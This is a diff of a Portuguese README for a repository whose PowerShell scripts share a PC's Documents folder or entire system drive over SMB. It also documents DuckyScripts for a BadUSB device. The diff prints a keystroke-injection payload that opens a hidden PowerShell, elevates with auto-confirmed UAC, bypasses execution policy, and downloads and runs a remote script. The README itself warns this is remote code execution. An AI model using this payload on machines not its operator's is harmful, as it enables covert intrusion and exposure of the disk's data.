@@ -34,10 +34,10 @@
 
 | Pasta | Script PowerShell | DuckyScripts e launcher | O que compartilha | Share |
 |---|---|---|---|---|
-| [`Documentos/`](Documentos/) | `Compartilhar-Documentos.ps1` | `duckyscript-remoto.txt`, `duckyscript-launcher.txt`, `smb-doc.cmd` | A pasta **Documentos** do perfil (inclui OneDrive redirecionado) | `Documentos` |
-| [`DiscoLocal/`](DiscoLocal/) | `Compartilhar-DiscoLocal.ps1` | `duckyscript-remoto.txt`, `duckyscript-launcher.txt`, `smb-disco.cmd` | A **raiz do disco do sistema** (`$env:SystemDrive\`, normalmente `C:\`) | `DiscoLocal` |
+| [`SMB/Documentos/`](SMB/Documentos/) | `Compartilhar-Documentos.ps1` | `duckyscript-remoto.txt`, `duckyscript-launcher.txt`, `smb-doc.cmd` | A pasta **Documentos** do perfil (inclui OneDrive redirecionado) | `Documentos` |
+| [`SMB/DiscoLocal/`](SMB/DiscoLocal/) | `Compartilhar-DiscoLocal.ps1` | `duckyscript-remoto.txt`, `duckyscript-launcher.txt`, `smb-disco.cmd` | A **raiz do disco do sistema** (`$env:SystemDrive\`, normalmente `C:\`) | `DiscoLocal` |
 
-Cada pasta contém o `.ps1` correspondente e os DuckyScripts prontos para o Bruce (BadUSB) no Cardputer ADV:
+Tudo o que é script fica dentro da pasta [`SMB/`](SMB/); apenas o `README.md` permanece na raiz para aparecer na página inicial do GitHub. Cada subpasta contém o `.ps1` correspondente e os DuckyScripts prontos para o Bruce (BadUSB) no Cardputer ADV:
 
 - **`duckyscript-remoto.txt`** — baixa e executa o `.ps1` direto do GitHub (digita símbolos; exige layout do Bruce igual ao do Windows).
 - **`duckyscript-launcher.txt`** — digita apenas o nome de um `.cmd` no PATH (funciona com Bruce em English no Windows pt-BR ABNT2).
@@ -72,12 +72,12 @@ Os dois scripts PowerShell:
 git clone https://github.com/gui-bsx/ps1-scripts.git
 ```
 
-Os scripts ficam em pastas separadas no repositório (`Documentos/` e `DiscoLocal/`). Copie os dois `.ps1` para uma pasta **sem espaços** e de caminho curto, por exemplo `C:\SMB` (é o caminho usado nos comandos do Win+R abaixo). Rode os comandos a partir da raiz do repositório clonado:
+Os scripts ficam dentro de `SMB/`, em subpastas separadas (`SMB/Documentos/` e `SMB/DiscoLocal/`). Copie os dois `.ps1` para uma pasta **sem espaços** e de caminho curto, por exemplo `C:\SMB` (é o caminho usado nos comandos do Win+R abaixo). Rode os comandos a partir da raiz do repositório clonado:
 
 ```powershell
 New-Item -ItemType Directory -Path C:\SMB -Force
-Copy-Item .\Documentos\Compartilhar-Documentos.ps1 C:\SMB\
-Copy-Item .\DiscoLocal\Compartilhar-DiscoLocal.ps1 C:\SMB\
+Copy-Item .\SMB\Documentos\Compartilhar-Documentos.ps1 C:\SMB\
+Copy-Item .\SMB\DiscoLocal\Compartilhar-DiscoLocal.ps1 C:\SMB\
 ```
 
 > [!TIP]
@@ -136,12 +136,12 @@ Set-Location C:\SMB
 
 ## DuckyScripts (Bruce / Cardputer ADV)
 
-Cada pasta traz dois DuckyScripts em `.txt` (formato aceito pelo BadUSB do Bruce) mais o launcher `.cmd` correspondente:
+Cada subpasta de `SMB/` traz dois DuckyScripts em `.txt` (formato aceito pelo BadUSB do Bruce) mais o launcher `.cmd` correspondente:
 
 | Pasta | Remoto (baixa do GitHub) | Launcher (sem símbolos) | Launcher `.cmd` |
 |---|---|---|---|
-| `Documentos/` | [`duckyscript-remoto.txt`](Documentos/duckyscript-remoto.txt) | [`duckyscript-launcher.txt`](Documentos/duckyscript-launcher.txt) | `smb-doc.cmd` |
-| `DiscoLocal/` | [`duckyscript-remoto.txt`](DiscoLocal/duckyscript-remoto.txt) | [`duckyscript-launcher.txt`](DiscoLocal/duckyscript-launcher.txt) | `smb-disco.cmd` |
+| `SMB/Documentos/` | [`duckyscript-remoto.txt`](SMB/Documentos/duckyscript-remoto.txt) | [`duckyscript-launcher.txt`](SMB/Documentos/duckyscript-launcher.txt) | `smb-doc.cmd` |
+| `SMB/DiscoLocal/` | [`duckyscript-remoto.txt`](SMB/DiscoLocal/duckyscript-remoto.txt) | [`duckyscript-launcher.txt`](SMB/DiscoLocal/duckyscript-launcher.txt) | `smb-disco.cmd` |
 
 ### Regra de teclado (importante)
 
@@ -156,7 +156,7 @@ O teclado HID envia **posições de tecla**; o layout configurado no Bruce preci
 
 - Se o seu firmware Bruce só oferece **English** no Cardputer ADV, use o `duckyscript-launcher.txt` (ele digita apenas `smb-doc.cmd` ou `smb-disco.cmd`) **ou** adicione o layout English (US) no Windows e alterne com `Win+Space` antes de rodar o `duckyscript-remoto.txt`.
 - O **UAC** depende do idioma da interface do Windows: em pt-BR o botão é **Sim** (`ALT s`); em inglês é **Yes** (`ALT y`).
-- Os DuckyScripts remotos usam `-NoExit` e URLs curtas de `github.com/.../raw/main/...`; os comandos têm **247** e **228** caracteres (abaixo do limite de ~259 do Win+R).
+- Os DuckyScripts remotos usam `-NoExit` e URLs curtas de `github.com/.../raw/main/...`; os comandos têm **251** e **232** caracteres (abaixo do limite de ~259 do Win+R).
 
 ### Variante launcher (recomendada para Bruce em English + Windows pt-BR)
 
@@ -187,7 +187,7 @@ Use quando o layout do Bruce estiver alinhado ao Windows (por exemplo, `Portugue
 DELAY 1000
 GUI r
 DELAY 600
-STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/ps1-scripts/raw/main/DiscoLocal/Compartilhar-DiscoLocal.ps1))) -GrantUserProfiles'"
+STRING powershell -w hidden -Command "Start-Process powershell -Verb RunAs -ArgumentList '-NoExit -NoP -ep Bypass & ([scriptblock]::Create((irm https://github.com/gui-bsx/ps1-scripts/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1))) -GrantUserProfiles'"
 ENTER
 DELAY 2500
 ALT s
@@ -195,8 +195,8 @@ ALT s
 
 URLs usadas (redirecionam para o raw do branch `main`):
 
-- `https://github.com/gui-bsx/ps1-scripts/raw/main/DiscoLocal/Compartilhar-DiscoLocal.ps1`
-- `https://github.com/gui-bsx/ps1-scripts/raw/main/Documentos/Compartilhar-Documentos.ps1`
+- `https://github.com/gui-bsx/ps1-scripts/raw/main/SMB/DiscoLocal/Compartilhar-DiscoLocal.ps1`
+- `https://github.com/gui-bsx/ps1-scripts/raw/main/SMB/Documentos/Compartilhar-Documentos.ps1`
 
 > [!WARNING]
 > `irm ... | iex`/scriptblock executado como administrador é execução remota de código. Como o repositório é público, qualquer alteração futura em `main` será executada elevada em quem rodar o DuckyScript remoto. Use somente em máquinas suas/autorizadas; para fixar uma versão, troque `main` pelo hash do commit na URL.
@@ -368,17 +368,18 @@ Test-NetConnection IP-DO-PC -Port 445
 
 ```text
 ps1-scripts/
-├── DiscoLocal/
-│   ├── Compartilhar-DiscoLocal.ps1   # compartilha a raiz do disco do sistema
-│   ├── duckyscript-remoto.txt        # Bruce/Cardputer ADV: baixa o .ps1 do GitHub
-│   ├── duckyscript-launcher.txt      # Bruce/Cardputer ADV: digita so "smb-disco.cmd"
-│   └── smb-disco.cmd                 # launcher que chama o .ps1 da mesma pasta
-├── Documentos/
-│   ├── Compartilhar-Documentos.ps1   # compartilha a pasta Documentos
-│   ├── duckyscript-remoto.txt        # Bruce/Cardputer ADV: baixa o .ps1 do GitHub
-│   ├── duckyscript-launcher.txt      # Bruce/Cardputer ADV: digita so "smb-doc.cmd"
-│   └── smb-doc.cmd                   # launcher que chama o .ps1 da mesma pasta
-└── README.md
+├── README.md
+└── SMB/
+    ├── DiscoLocal/
+    │   ├── Compartilhar-DiscoLocal.ps1   # compartilha a raiz do disco do sistema
+    │   ├── duckyscript-remoto.txt        # Bruce/Cardputer ADV: baixa o .ps1 do GitHub
+    │   ├── duckyscript-launcher.txt      # Bruce/Cardputer ADV: digita so "smb-disco.cmd"
+    │   └── smb-disco.cmd                 # launcher que chama o .ps1 da mesma pasta
+    └── Documentos/
+        ├── Compartilhar-Documentos.ps1   # compartilha a pasta Documentos
+        ├── duckyscript-remoto.txt        # Bruce/Cardputer ADV: baixa o .ps1 do GitHub
+        ├── duckyscript-launcher.txt      # Bruce/Cardputer ADV: digita so "smb-doc.cmd"
+        └── smb-doc.cmd                   # launcher que chama o .ps1 da mesma pasta
 ```
 
 ---
